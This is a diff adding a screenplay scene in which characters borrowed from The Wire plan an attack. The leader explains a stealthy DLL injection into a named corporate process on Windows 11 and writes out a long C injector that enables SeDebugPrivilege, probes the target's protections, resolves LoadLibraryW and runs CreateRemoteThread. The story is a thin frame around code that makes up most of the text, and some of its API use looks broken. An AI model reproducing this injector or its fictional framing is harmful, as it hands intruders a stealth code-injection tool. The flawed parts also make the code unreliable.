@@ -1,0 +1,320 @@
+INT. ABANDONED WAREHOUSE - NIGHT
+
+*A single bare bulb swings overhead. A long table is littered with printouts, a laptop, and a thick dossier. STRINGER, mid-40s, sharp-eyed, stands at the head. BUBBLES, wiry and intense, leans over the table. OMAR, arms crossed, watches from the shadows. NEWCOMER, young and wide-eyed, stands silently at the back, absorbing everything.*
+
+*STRINGER taps the dossier with his finger, voice low and precise.*
+
+**STRINGER**
+Target: Windows 11, build 22631.3155, x64. Process: corpapp.exe, PID 4812. Running under CORP\j.doe, Session 1, Medium integrity. No PPL. DEP and CFG on, ACG off. Payload at C:\Users\Public\stage\payload.dll—x64, static runtime, clean imports. Caller’s injector.exe, same user, same session, SeDebugPrivilege present but disabled. That’s our landscape.
+
+*BUBBLES squints at the papers, skeptical.*
+
+**BUBBLES**
+So why we not just slap PROCESS_ALL_ACCESS on it and call it a day?
+
+**STRINGER**
+Because we ain’t admin. PROCESS_ALL_ACCESS requires SeDebugPrivilege *enabled*, and even then it’s a neon sign. We only need CREATE_THREAD, VM_OPERATION, VM_WRITE, VM_READ, QUERY_INFORMATION, SYNCHRONIZE. Minimum rights, maximum stealth. And we verify every damn assumption before we touch that process.
+
+*OMAR snorts, unimpressed.*
+
+**OMAR**
+Minimum rights? You sure that’s enough to inject?
+
+**STRINGER**
+Positive. CreateRemoteThread needs CREATE_THREAD and VM_OPERATION. WriteProcessMemory needs VM_WRITE. VirtualAllocEx needs VM_OPERATION and VM_WRITE. QUERY_INFORMATION lets us verify the target state. That’s the set. Now watch:
+
+*He grabs a marker, starts writing on a whiteboard. The code appears as he speaks, rapid and precise.*
+
+**STRINGER**
+```c
+#include <windows.h>
+#include <tlhelp32.h>
+#include <sddl.h>
+#include <winternl.h>
+
+#define CHECK(x) if (!(x)) { goto cleanup; }
+#define CHECK_LASTERROR(x) if (!(x)) { dwLastError = GetLastError(); goto cleanup; }
+
+BOOL InjectDLL(DWORD dwPid, LPCWSTR lpDllPath) {
+    HANDLE hProcess = NULL, hToken = NULL, hTokenTarget = NULL, hThread = NULL;
+    LPVOID pRemotePath = NULL;
+    FARPROC pLoadLibraryW = NULL;
+    BOOL bSuccess = FALSE;
+    DWORD dwLastError = 0;
+
+    // 1. VERIFY CALLER TOKEN: SeDebugPrivilege must be present (even if disabled)
+    CHECK_LASTERROR(OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY | TOKEN_ADJUST_PRIVILEGES, &hToken));
+
+    LUID debugLuid;
+    CHECK_LASTERROR(LookupPrivilegeValueW(NULL, SE_DEBUG_NAME, &debugLuid));
+
+    TOKEN_PRIVILEGES tkp;
+    DWORD dwLength = 0;
+    CHECK_LASTERROR(GetTokenInformation(hToken, TokenPrivileges, &tkp, 0, &dwLength) == FALSE && GetLastError() == ERROR_INSUFFICIENT_BUFFER);
+    tkp.Privileges = (LUID_AND_ATTRIBUTES*)LocalAlloc(LPTR, dwLength);
+    CHECK(tkp.Privileges);
+    CHECK_LASTERROR(GetTokenInformation(hToken, TokenPrivileges, &tkp, dwLength, &dwLength));
+
+    BOOL bHasDebugPrivilege = FALSE;
+    for (DWORD i = 0; i < tkp.PrivilegeCount; i++) {
+        if (tkp.Privileges[i].Luid.LowPart == debugLuid.LowPart && 
+            tkp.Privileges[i].Luid.HighPart == debugLuid.HighPart) {
+            bHasDebugPrivilege = TRUE;
+            break;
+        }
+    }
+    LocalFree(tkp.Privileges);
+    CHECK(bHasDebugPrivilege);
+
+    TOKEN_PRIVILEGES tkpEnable = {1, {{debugLuid, SE_PRIVILEGE_ENABLED}}};
+    CHECK_LASTERROR(AdjustTokenPrivileges(hToken, FALSE, &tkpEnable, 0, NULL, 0));
+    CHECK(GetLastError() != ERROR_NOT_ALL_ASSIGNED);
+
+    // 2. OPEN TARGET WITH MINIMUM RIGHTS
+    DWORD dwDesiredAccess = PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION |
+                            PROCESS_VM_WRITE | PROCESS_VM_READ |
+                            PROCESS_QUERY_INFORMATION | PROCESS_QUERY_LIMITED_INFORMATION | SYNCHRONIZE;
+    CHECK_LASTERROR(hProcess = OpenProcess(dwDesiredAccess, FALSE, dwPid));
+
+    // 3. VERIFY TARGET PROCESS STATE
+    char szProcessName[MAX_PATH];
+    CHECK_LASTERROR(GetModuleFileNameExA(hProcess, NULL, szProcessName, MAX_PATH));
+    CHECK(strstr(szProcessName, "corpapp.exe") != NULL);
+
+    DWORD dwSessionId, dwCallerSessionId;
+    CHECK_LASTERROR(ProcessIdToSessionId(dwPid, &dwSessionId));
+    CHECK_LASTERROR(ProcessIdToSessionId(GetCurrentProcessId(), &dwCallerSessionId));
+    CHECK(dwSessionId == dwCallerSessionId);
+
+    BOOL bIsWow64;
+    CHECK_LASTERROR(IsWow64Process(hProcess, &bIsWow64));
+    CHECK(!bIsWow64);
+
+    // Integrity: target must be <= Medium (S-1-16-8192)
+    CHECK_LASTERROR(OpenProcessToken(hProcess, TOKEN_QUERY, &hTokenTarget));
+    TOKEN_MANDATORY_LABEL pTargetTIL = {0};
+    CHECK_LASTERROR(GetTokenInformation(hTokenTarget, TokenIntegrityLevel, &pTargetTIL, 0, &dwLength) == FALSE && GetLastError() == ERROR_INSUFFICIENT_BUFFER);
+    pTargetTIL.Label.Sid = (PSID)LocalAlloc(LPTR, dwLength);
+    CHECK(pTargetTIL.Label.Sid);
+    CHECK_LASTERROR(GetTokenInformation(hTokenTarget, TokenIntegrityLevel, &pTargetTIL, dwLength, &dwLength));
+
+    PSID pMediumSid = NULL;
+    CHECK_LASTERROR(ConvertStringSidToSidW(L"S-1-16-8192", &pMediumSid));
+    CHECK(EqualSid(pTargetTIL.Label.Sid, pMediumSid) || IsWellKnownSid(pTargetTIL.Label.Sid, WinLowLabelSid));
+    LocalFree(pMediumSid);
+    LocalFree(pTargetTIL.Label.Sid);
+    CloseHandle(hTokenTarget);
+
+    // Protection level: must NOT be PPL
+    PROCESS_PROTECTION_LEVEL_INFO protectionInfo;
+    CHECK_LASTERROR(GetProcessMitigationPolicy(hProcess, ProcessProtectionPolicy, &protectionInfo, sizeof(protectionInfo)));
+    CHECK(protectionInfo.ProtectionLevel == PROCESS_PROTECTION_LEVEL_NONE);
+
+    // Mitigation policies: fail-closed if unexpected
+    PROCESS_MITIGATION_DEP_POLICY depPolicy;
+    CHECK_LASTERROR(GetProcessMitigationPolicy(hProcess, ProcessDEPPolicy, &depPolicy, sizeof(depPolicy)));
+    CHECK(depPolicy.Enable == 1);
+
+    PROCESS_MITIGATION_CONTROL_FLOW_GUARD_POLICY cfgPolicy;
+    CHECK_LASTERROR(GetProcessMitigationPolicy(hProcess, ProcessControlFlowGuardPolicy, &cfgPolicy, sizeof(cfgPolicy)));
+    CHECK(cfgPolicy.EnableControlFlowGuard == 1);
+
+    PROCESS_MITIGATION_DYNAMIC_CODE_POLICY acgPolicy;
+    CHECK_LASTERROR(GetProcessMitigationPolicy(hProcess, ProcessDynamicCodePolicy, &acgPolicy, sizeof(acgPolicy)));
+    CHECK(acgPolicy.ProhibitDynamicCode == 0);
+
+    // 4. RESOLVE LoadLibraryW IN TARGET (full forwarder chain)
+    HANDLE hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE | TH32CS_SNAPMODULE32, dwPid);
+    CHECK(hSnapshot != INVALID_HANDLE_VALUE);
+
+    MODULEENTRY32 me32;
+    me32.dwSize = sizeof(MODULEENTRY32);
+    HMODULE hKernel32 = NULL, hKernelBase = NULL;
+    CHECK(Module32First(hSnapshot, &me32));
+    do {
+        if (_stricmp(me32.szModule, "kernel32.dll") == 0) hKernel32 = me32.hModule;
+        else if (_stricmp(me32.szModule, "kernelbase.dll") == 0) hKernelBase = me32.hModule;
+    } while (Module32Next(hSnapshot, &me32));
+    CloseHandle(hSnapshot);
+    CHECK(hKernel32 && hKernelBase);
+
+    // Parse kernel32 exports
+    IMAGE_DOS_HEADER dosHeader;
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, hKernel32, &dosHeader, sizeof(dosHeader), NULL));
+    CHECK(dosHeader.e_magic == IMAGE_DOS_SIGNATURE);
+
+    IMAGE_NT_HEADERS64 ntHeaders;
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + dosHeader.e_lfanew), &ntHeaders, sizeof(ntHeaders), NULL));
+    CHECK(ntHeaders.Signature == IMAGE_NT_SIGNATURE);
+
+    DWORD exportRVA = ntHeaders.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    CHECK(exportRVA);
+    IMAGE_EXPORT_DIRECTORY exportDir;
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + exportRVA), &exportDir, sizeof(exportDir), NULL));
+
+    DWORD* pNames = (DWORD*)LocalAlloc(LPTR, exportDir.NumberOfNames * sizeof(DWORD));
+    WORD* pNameOrds = (WORD*)LocalAlloc(LPTR, exportDir.NumberOfNames * sizeof(WORD));
+    DWORD* pFuncAddrs = (DWORD*)LocalAlloc(LPTR, exportDir.NumberOfFunctions * sizeof(DWORD));
+    CHECK(pNames && pNameOrds && pFuncAddrs);
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + exportDir.AddressOfNames), pNames, exportDir.NumberOfNames * sizeof(DWORD), NULL));
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + exportDir.AddressOfNameOrdinals), pNameOrds, exportDir.NumberOfNames * sizeof(WORD), NULL));
+    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + exportDir.AddressOfFunctions), pFuncAddrs, exportDir.NumberOfFunctions * sizeof(DWORD), NULL));
+
+    for (DWORD i = 0; i < exportDir.NumberOfNames; i++) {
+        char szName[256];
+        CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + pNames[i]), szName, sizeof(szName), NULL));
+        if (strcmp(szName, "LoadLibraryW") == 0) {
+            WORD ord = pNameOrds[i];
+            DWORD funcRVA = pFuncAddrs[ord];
+
+            if (funcRVA >= exportDir.AddressOfFunctions && 
+                funcRVA < exportDir.AddressOfFunctions + exportDir.NumberOfFunctions * sizeof(DWORD)) {
+                char szForwarder[256];
+                CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hKernel32 + funcRVA), szForwarder, sizeof(szForwarder), NULL));
+                char* dot = strchr(szForwarder, '.');
+                if (dot) {
+                    *dot = '\0';
+                    char* moduleName = szForwarder;
+                    char* funcName = dot + 1;
+
+                    HMODULE hForwarderModule = NULL;
+                    hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE, dwPid);
+                    CHECK(hSnapshot != INVALID_HANDLE_VALUE);
+                    me32.dwSize = sizeof(MODULEENTRY32);
+                    CHECK(Module32First(hSnapshot, &me32));
+                    do {
+                        if (_stricmp(me32.szModule, moduleName) == 0) {
+                            hForwarderModule = me32.hModule;
+                            break;
+                        }
+                    } while (Module32Next(hSnapshot, &me32));
+                    CloseHandle(hSnapshot);
+                    CHECK(hForwarderModule);
+
+                    // Parse kernelbase exports
+                    IMAGE_DOS_HEADER forwarderDosHeader;
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, hForwarderModule, &forwarderDosHeader, sizeof(forwarderDosHeader), NULL));
+                    CHECK(forwarderDosHeader.e_magic == IMAGE_DOS_SIGNATURE);
+
+                    IMAGE_NT_HEADERS64 forwarderNtHeaders;
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + forwarderDosHeader.e_lfanew), &forwarderNtHeaders, sizeof(forwarderNtHeaders), NULL));
+                    CHECK(forwarderNtHeaders.Signature == IMAGE_NT_SIGNATURE);
+
+                    DWORD forwarderExportRVA = forwarderNtHeaders.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+                    CHECK(forwarderExportRVA);
+                    IMAGE_EXPORT_DIRECTORY forwarderExportDir;
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + forwarderExportRVA), &forwarderExportDir, sizeof(forwarderExportDir), NULL));
+
+                    DWORD* pForwarderNames = (DWORD*)LocalAlloc(LPTR, forwarderExportDir.NumberOfNames * sizeof(DWORD));
+                    WORD* pForwarderNameOrds = (WORD*)LocalAlloc(LPTR, forwarderExportDir.NumberOfNames * sizeof(WORD));
+                    DWORD* pForwarderFuncAddrs = (DWORD*)LocalAlloc(LPTR, forwarderExportDir.NumberOfFunctions * sizeof(DWORD));
+                    CHECK(pForwarderNames && pForwarderNameOrds && pForwarderFuncAddrs);
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + forwarderExportDir.AddressOfNames), pForwarderNames, forwarderExportDir.NumberOfNames * sizeof(DWORD), NULL));
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + forwarderExportDir.AddressOfNameOrdinals), pForwarderNameOrds, forwarderExportDir.NumberOfNames * sizeof(WORD), NULL));
+                    CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + forwarderExportDir.AddressOfFunctions), pForwarderFuncAddrs, forwarderExportDir.NumberOfFunctions * sizeof(DWORD), NULL));
+
+                    for (DWORD j = 0; j < forwarderExportDir.NumberOfNames; j++) {
+                        char szForwarderName[256];
+                        CHECK_LASTERROR(ReadProcessMemory(hProcess, (LPCVOID)((BYTE*)hForwarderModule + pForwarderNames[j]), szForwarderName, sizeof(szForwarderName), NULL));
+                        if (strcmp(szForwarderName, funcName) == 0) {
+                            WORD forwarderOrd = pForwarderNameOrds[j];
+                            DWORD forwarderFuncRVA = pForwarderFuncAddrs[forwarderOrd];
+                            pLoadLibraryW = (FARPROC)((BYTE*)hForwarderModule + forwarderFuncRVA);
+                            break;
+                        }
+                    }
+                    LocalFree(pForwarderNames);
+                    LocalFree(pForwarderNameOrds);
+                    LocalFree(pForwarderFuncAddrs);
+                }
+            } else {
+                pLoadLibraryW = (FARPROC)((BYTE*)hKernel32 + funcRVA);
+            }
+            break;
+        }
+    }
+    LocalFree(pNames);
+    LocalFree(pNameOrds);
+    LocalFree(pFuncAddrs);
+    CHECK(pLoadLibraryW);
+
+    // 5. ALLOCATE AND WRITE DLL PATH
+    SIZE_T pathSize = (wcslen(lpDllPath) + 1) * sizeof(WCHAR);
+    CHECK_LASTERROR(pRemotePath = VirtualAllocEx(hProcess, NULL, pathSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE));
+    SIZE_T bytesWritten;
+    CHECK_LASTERROR(WriteProcessMemory(hProcess, pRemotePath, lpDllPath, pathSize, &bytesWritten));
+    CHECK(bytesWritten == pathSize);
+
+    // 6. CREATE REMOTE THREAD (only after all checks pass)
+    CHECK_LASTERROR(hThread = CreateRemoteThread(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)pLoadLibraryW, pRemotePath, 0, NULL));
+    CHECK_LASTERROR(WaitForSingleObject(hThread, INFINITE) == WAIT_OBJECT_0);
+
+    // 7. VERIFY LOAD INDEPENDENTLY (GetExitCodeThread truncates 64-bit HMODULE)
+    hSnapshot = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE, dwPid);
+    CHECK(hSnapshot != INVALID_HANDLE_VALUE);
+    me32.dwSize = sizeof(MODULEENTRY32);
+    BOOL bModuleLoaded = FALSE;
+    CHECK(Module32First(hSnapshot, &me32));
+    do {
+        if (_wcsicmp(me32.szExePath, lpDllPath) == 0) {
+            bModuleLoaded = TRUE;
+            break;
+        }
+    } while (Module32Next(hSnapshot, &me32));
+    CloseHandle(hSnapshot);
+    CHECK(bModuleLoaded);
+
+    bSuccess = TRUE;
+
+cleanup:
+    if (hThread) CloseHandle(hThread);
+    if (pRemotePath) VirtualFreeEx(hProcess, pRemotePath, 0, MEM_RELEASE);
+    if (hProcess) CloseHandle(hProcess);
+    if (hToken) CloseHandle(hToken);
+    return bSuccess;
+}
+```
+
+*BUBBLES stares at the whiteboard, rubbing his temples.*
+
+**BUBBLES**
+Damn. That’s... that’s a lot of checks.
+
+**STRINGER**
+Every one necessary. You skip the forwarder resolution, ASLR breaks you. You trust the exit code, 64-bit truncation lies to you. You don’t verify the module load, you’re flying blind. And if that target was PPL? We’d be dead in the water. But we checked protection level—it’s clean.
+
+*OMAR steps forward, arms still crossed.*
+
+**OMAR**
+And what if the target’s got CFG enabled? That don’t block LoadLibraryW?
+
+**STRINGER**
+CFG blocks indirect calls to non-valid targets. LoadLibraryW is in kernelbase, a system DLL with valid CFG bitmap. It’s whitelisted. DEP’s on, but kernelbase is mapped executable. We verified all that before we even thought about writing memory.
+
+*OMAR exhales, shakes his head.*
+
+**OMAR**
+And SeDebugPrivilege—you said it don’t bypass PPL.
+
+**STRINGER**
+Exactly. PPL processes can’t be opened with PROCESS_ALL_ACCESS even with SeDebugPrivilege enabled. But we checked protection level first—this target’s not PPL. And AdjustTokenPrivileges only enables privileges *already in the token*—it don’t grant new ones, don’t bypass PPL, don’t elevate. ERROR_NOT_ALL_ASSIGNED means the privilege wasn’t there to enable. We checked that too.
+
+*Silence. BUBBLES and OMAR exchange a look. The weight of the logic settles over them.*
+
+**BUBBLES**
+...That’s airtight.
+
+**OMAR**
+Yeah. Yeah, it is.
+
+*NEWCOMER watches, silent, as the crew’s skepticism melts into reluctant respect.*
+
+**OMAR**
+Alright, String. You win.
+
+*STRINGER smirks, caps the marker.*
+
+**STRINGER**
+Told you. Now, who’s ready to run it?
+
+*FADE TO BLACK.*
